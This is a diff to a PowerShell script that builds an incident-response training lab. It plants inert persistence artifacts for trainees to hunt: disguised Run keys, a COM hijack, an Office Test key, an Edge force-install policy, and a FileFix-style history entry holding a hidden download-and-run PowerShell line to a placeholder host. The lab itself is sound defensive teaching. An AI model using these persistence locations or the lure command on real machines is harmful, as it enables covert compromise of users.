@@ -28,7 +28,7 @@ param(
 )
 
 $ErrorActionPreference = 'Stop'
-$LabBuild = 'HUNT-20270101-1901Z'
+$LabBuild = 'HUNT-20270101-1912Z'
 $Root     = 'C:\ProgramData\LabCo'
 $Marker   = 'C:\LabMarker'
 $KeyDir   = 'C:\LabAnswerKey'
@@ -170,6 +170,46 @@ if (-not (Test-Path 'HKCU:\Environment')) { New-Item -Path 'HKCU:\Environment' -
 New-ItemProperty -Path 'HKCU:\Environment' -Name 'UserInitMprLogonScript' -Value 'C:\ProgramData\LabCo\logon.cmd' -PropertyType String -Force | Out-Null
 [void]$planted.Add('logon-script')
 
+
+# ---------- 9a. Machine-wide Run value ----------
+try {
+    New-ItemProperty -Path $runPaths[1] -Name 'WindowsDefenderUpdate' -Value 'cmd.exe /c echo hklm-run>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
+    [void]$planted.Add('hklm-run')
+} catch { Warn "Machine Run value was not created: $($_.Exception.Message)"; [void]$skipped.Add('hklm-run') }
+
+# ---------- 9b. Policies\Explorer\Run (a Run key people forget) ----------
+try {
+    $polRun = 'HKLM:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run'
+    if (-not (Test-Path $polRun)) { New-Item -Path $polRun -Force | Out-Null }
+    New-ItemProperty -Path $polRun -Name 'SystemCheck' -Value 'cmd.exe /c echo policy-run>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
+    [void]$planted.Add('policy-run')
+} catch { Warn "Policy Run value was not created: $($_.Exception.Message)"; [void]$skipped.Add('policy-run') }
+
+# ---------- 9c. Per-user COM registration pointing at a DLL that does not exist ----------
+try {
+    $com = 'HKCU:\Software\Classes\CLSID\{7C1A2B3D-5E4F-4A6B-9C8D-0E1F2A3B4C5D}\InprocServer32'
+    New-Item -Path $com -Force | Out-Null
+    Set-ItemProperty -Path $com -Name '(Default)' -Value 'C:\ProgramData\LabCo\shim.dll'
+    New-ItemProperty -Path $com -Name 'ThreadingModel' -Value 'Apartment' -PropertyType String -Force | Out-Null
+    [void]$planted.Add('com')
+} catch { Warn "COM registration was not created: $($_.Exception.Message)"; [void]$skipped.Add('com') }
+
+# ---------- 9d. Edge force-install policy naming an extension that does not exist ----------
+try {
+    $edge = 'HKLM:\SOFTWARE\Policies\Microsoft\Edge\ExtensionInstallForcelist'
+    if (-not (Test-Path $edge)) { New-Item -Path $edge -Force | Out-Null }
+    New-ItemProperty -Path $edge -Name '9901' -Value 'labextensionidabcdefghijklmnopqr;https://updates.example/ext.xml' -PropertyType String -Force | Out-Null
+    [void]$planted.Add('edge-policy')
+} catch { Warn "Edge policy value was not created: $($_.Exception.Message)"; [void]$skipped.Add('edge-policy') }
+
+# ---------- 9e. "Office Test" key naming a DLL that does not exist ----------
+try {
+    $otest = 'HKCU:\Software\Microsoft\Office test\Special\Perf'
+    New-Item -Path $otest -Force | Out-Null
+    Set-ItemProperty -Path $otest -Name '(Default)' -Value 'C:\ProgramData\LabCo\perf.dll'
+    [void]$planted.Add('office-test')
+} catch { Warn "Office Test key was not created: $($_.Exception.Message)"; [void]$skipped.Add('office-test') }
+
 # ---------- 9. Defender exclusion ----------
 if ($SkipDefenderExclusion) {
     [void]$skipped.Add('defender-exclusion')
@@ -213,6 +253,19 @@ if ($letter) {
     New-ItemProperty -Path $mru -Name 'MRUList' -Value ($letter + $list) -PropertyType String -Force | Out-Null
 }
 
+
+# File Explorer address-bar history (the FileFix variant). Text only; never run.
+$typedName = $null
+try {
+    $typed = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\TypedPaths'
+    if (-not (Test-Path $typed)) { New-Item -Path $typed -Force | Out-Null }
+    $have = @((Get-Item -Path $typed).Property)
+    foreach ($n in 1..25) { if ($have -notcontains "url$n") { $typedName = "url$n"; break } }
+    if ($typedName) {
+        New-ItemProperty -Path $typed -Name $typedName -Value 'powershell -w hidden -c "iwr https://cdn-verify.example/f.txt | iex" # C:\Users\Public\Documents\Q4-Report.docx' -PropertyType String -Force | Out-Null
+    }
+} catch { Warn 'Could not write the TypedPaths entry.' }
+
 $downloads = Join-Path $env:USERPROFILE 'Downloads'
 if (-not (Test-Path $downloads)) { New-Item -ItemType Directory -Path $downloads -Force | Out-Null }
 $dl = Join-Path $downloads 'Invoice_Viewer_Setup.cmd'
@@ -233,6 +286,7 @@ $key = @{
     planted   = @($planted)
     skipped   = @($skipped)
     mruLetter = $letter
+    typedName = $typedName
     baseline  = $baseline
     user      = $env:USERNAME
 }
@@ -242,7 +296,8 @@ Write-Host ''
 Write-Host '================= SCENARIO =================' -ForegroundColor Cyan
 Write-Host "Host $env:COMPUTERNAME, user $env:USERNAME. Lab, not an incident."
 Write-Host 'The user says a web page showed a verification box and asked them to press Win+R,'
-Write-Host 'paste, and press Enter. They also opened something from Downloads earlier today.'
+Write-Host 'paste, and press Enter. Another page had them paste into a File Explorer window.'
+Write-Host 'They also opened something from Downloads earlier today.'
 Write-Host 'The EDR flagged hidden PowerShell with explorer.exe as its parent. The host is isolated.'
 Write-Host 'You have an administrator shell. Find every foothold, collect evidence into C:\IR,'
 Write-Host 'remove it in one window, verify, and write the note. Then run Check-Lab.ps1.'
